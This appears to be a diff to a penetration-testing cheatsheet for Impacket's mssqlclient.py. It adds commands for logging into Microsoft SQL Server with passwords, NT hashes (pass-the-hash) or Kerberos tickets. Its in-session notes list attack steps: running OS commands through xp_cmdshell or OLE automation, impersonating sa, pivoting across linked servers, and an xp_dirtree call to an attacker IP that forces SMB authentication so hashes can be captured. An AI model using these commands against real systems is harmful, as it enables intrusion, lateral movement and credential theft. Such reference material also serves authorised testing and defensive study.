@@ -1,8 +1,34 @@
-% Impacket MSSQL Client
+% mssql, impacket
+@ vars-common
 
-;$ ip: $ip
-;$ username: ''
-;$ password:  ''
+# mssqlclient: connect with domain (windows) auth
+mssqlclient.py -windows-auth '<domain>/<user>:<password>@<ip>'
 
-# MSSQLClient connect with username/password
-mssqlclient.py -show '<username>':'<password>'@<ip> -windows-auth
+# mssqlclient: connect with SQL login
+mssqlclient.py '<user>:<password>@<ip>'
+
+# mssqlclient: connect with NT hash
+mssqlclient.py -windows-auth -hashes ':<hash>' '<domain>/<user>@<ip>'
+
+# mssqlclient: connect with Kerberos ticket (KRB5CCNAME)
+mssqlclient.py -k -no-pass '<domain>/<user>@<host_fqdn>'
+
+# mssqlclient: show SQL replies as they come, pick DB / named instance
+mssqlclient.py -show -db master '<user>:<password>@<ip>'
+
+# mssqlclient: run a single query non-interactively
+mssqlclient.py -windows-auth '<domain>/<user>:<password>@<ip>' -q 'SELECT @@version'
+
+# mssqlclient: run a script file of queries
+mssqlclient.py -windows-auth '<domain>/<user>:<password>@<ip>' -file queries.sql
+
+; In-session commands (type `help`):
+;   xp_cmdshell whoami  (after enable_xp_cmdshell) — run OS commands
+;   enable_ole / sp_oacreate — OLE automation command exec if xp_cmdshell blocked
+;   exec_as_login sa / exec_as_user dbo — impersonate (see enum_impersonate)
+;   use_link <server> then enable_xp_cmdshell — hop across linked servers
+;   enum_db, enum_logins, enum_users, enum_impersonate, enum_links
+;   exec_as_login <login>, exec_as_user <user>
+;   enable_xp_cmdshell, xp_cmdshell <cmd>
+;   xp_dirtree \\<attacker_ip>\x   (forces SMB auth to you)
+;   use_link <server>, sp_linkedservers
